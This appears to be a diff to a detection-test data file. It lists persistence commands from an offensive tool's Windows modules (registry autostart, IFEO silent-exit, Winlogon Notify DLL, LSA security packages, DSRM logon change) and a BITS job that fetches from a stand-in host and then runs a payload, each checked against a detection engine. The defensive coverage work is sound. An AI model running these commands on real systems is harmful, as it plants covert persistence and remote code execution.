@@ -1,6 +1,6 @@
 {
   "source": "github.com/CyberStrikeus/CyberStrike, packages/cyberstrike/src/tool/winhook/persistence.ts, linuxhook/persistence.ts and the shared.ts beside each, read 2026-12-10",
-  "what": "The command that plants persistence in each module of the two files, as the source builds it and as its runner starts it: `cmd.exe /c <command>`, `powershell.exe ... -Command <script>` (the default on Windows) and, on Linux, the script handed to `bash -c`. One command a module and mode; where a module has several ways in, the first the source lists. Sample values (c:\\p.exe, /tmp/p.sh) stand where the operator's go. `named` is what AAH-004 calls the command; an empty list is a command it does not name, with the reason.",
+  "what": "One command for each module and mode of the two files, copied by hand from the source with sample values (c:\\p.exe, /tmp/p.sh) where the operator's go, and wrapped as the source's runner starts it: `cmd.exe /c <command>`, `powershell.exe ... -Command <script>` (the default on Windows) and, on Linux, the script handed to `bash -c`. A cmd entry is one whole command of the several a module runs. A PowerShell or Linux entry is the lines of the module's script that plant the persistence: the lines that query, print and clean up are left out and a trailing status message may be cut short, so the whole scripts were not run through the engine. Where a module offers several ways in, the entry is one of them, and `argument` names it when it is not what the module does by default; the other ways are not in this file. `named` is what AAH-004 calls the command; an empty list is a command it does not name, with the reason.",
   "left_out": "Modules that plant nothing on the host they run on: PAM, kernel module and dpkg trigger on Linux (they list and advise), WSUS and Group Policy on Windows (they act on a server or a domain), and the cmd mode of the WMI module, which prints the commands and runs none of them.",
   "entries": [
     {
@@ -77,6 +77,7 @@
     {
       "module": "dsrmAbuse",
       "mode": "cmd",
+      "argument": "--action enable-network",
       "command": "cmd.exe /c reg add \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa\" /v \"DsrmAdminLogonBehavior\" /t REG_DWORD /d 2 /f",
       "named": [],
       "why_not": "Changes who may log on, and starts nothing: not persistence as AAH-004 names it."
@@ -92,6 +93,7 @@
     {
       "module": "ifeoPersist",
       "mode": "cmd",
+      "argument": "--method silent-exit",
       "command": "cmd.exe /c reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\SilentProcessExit\\notepad.exe\" /v \"MonitorProcess\" /t REG_SZ /d \"c:\\p.exe\" /f",
       "named": [
         "registry_autostart_persistence"
@@ -100,6 +102,7 @@
     {
       "module": "winlogonPersist",
       "mode": "cmd",
+      "argument": "--key notify",
       "command": "cmd.exe /c reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Notify\\CyberStrike\" /v \"DLLName\" /t REG_SZ /d \"c:\\p.dll\" /f",
       "named": [
         "registry_autostart_persistence"
@@ -202,6 +205,7 @@
     {
       "module": "startupPersist",
       "mode": "powershell",
+      "argument": "--method gpo_script",
       "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$dest = Join-Path $gpoPath $destName\nCopy-Item \\\"c:\\p.exe\\\" $dest -Force\n$iniPath = Join-Path (Split-Path $gpoPath) \\\"scripts.ini\\\"\nAdd-Content $iniPath ($section + \\\"`r`n\\\" + ($entry -join \\\"`r`n\\\"))\"",
       "named": [],
       "why_not": "The destination is built by `Join-Path` from a variable, which is not followed."
@@ -209,9 +213,10 @@
     {
       "module": "bitsPersist",
       "mode": "powershell",
-      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$job = Start-BitsTransfer -DisplayName 'WindowsUpdateCheck' -Source 'http://198.51.100.7/u' -Destination 'c:\\u.tmp' -Asynchronous -Priority Low\"",
-      "named": [],
-      "why_not": "`Start-BitsTransfer` starts a transfer; the command it runs afterwards is set through a COM object."
+      "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$job = Start-BitsTransfer -DisplayName 'WindowsUpdateCheck' -Source 'http://198.51.100.7/u' -Destination 'c:\\u.tmp' -Asynchronous -Priority Low\n$jobId = $job.JobId\nbitsadmin /setnotifycmdline \\\"{$jobId}\\\" \\\"c:\\p.exe\\\" \\\"c:\\p.exe\\\" 2>&1 | Out-Null\"",
+      "named": [
+        "bits_job_persistence"
+      ]
     },
     {
       "module": "printMonitorPersist",
@@ -224,6 +229,7 @@
     {
       "module": "sspPersist",
       "mode": "powershell",
+      "argument": "--method registry",
       "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$sspKey = 'HKLM:\\SYSTEM\\CurrentControlSet\\Control\\Lsa'\n$current = (Get-ItemProperty $sspKey -Name 'Security Packages').'Security Packages'\nif ($dllName -notin $current) {\n  $updated = $current + $dllName\n  Set-ItemProperty $sspKey -Name 'Security Packages' -Value $updated\n}\"",
       "named": [
         "registry_autostart_persistence"
@@ -240,6 +246,7 @@
     {
       "module": "dsrmAbuse",
       "mode": "powershell",
+      "argument": "--action enable-network",
       "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$dsrmKey = 'HKLM:\\SYSTEM\\CurrentControlSet\\Control\\Lsa'\nSet-ItemProperty $dsrmKey -Name DsrmAdminLogonBehavior -Value 2 -Type DWord -Force\"",
       "named": [],
       "why_not": "As in cmd mode."
@@ -255,6 +262,7 @@
     {
       "module": "ifeoPersist",
       "mode": "powershell",
+      "argument": "--method silent-exit",
       "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$silentKey = \\\"HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\SilentProcessExit\\notepad.exe\\\"\nSet-ItemProperty $silentKey -Name ReportingMode -Value 1 -Type DWord\nSet-ItemProperty $silentKey -Name MonitorProcess -Value 'c:\\p.exe' -Type String\"",
       "named": [
         "registry_autostart_persistence"
@@ -263,6 +271,7 @@
     {
       "module": "winlogonPersist",
       "mode": "powershell",
+      "argument": "--key notify",
       "command": "powershell.exe -NoProfile -NonInteractive -ExecutionPolicy Bypass -Command \"$notifyPath = 'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Notify\\CyberStrike'\nSet-ItemProperty $notifyPath -Name DLLName -Value 'c:\\p.dll' -Type String\nSet-ItemProperty $notifyPath -Name Logon -Value 'Handler' -Type String\"",
       "named": [
         "registry_autostart_persistence"
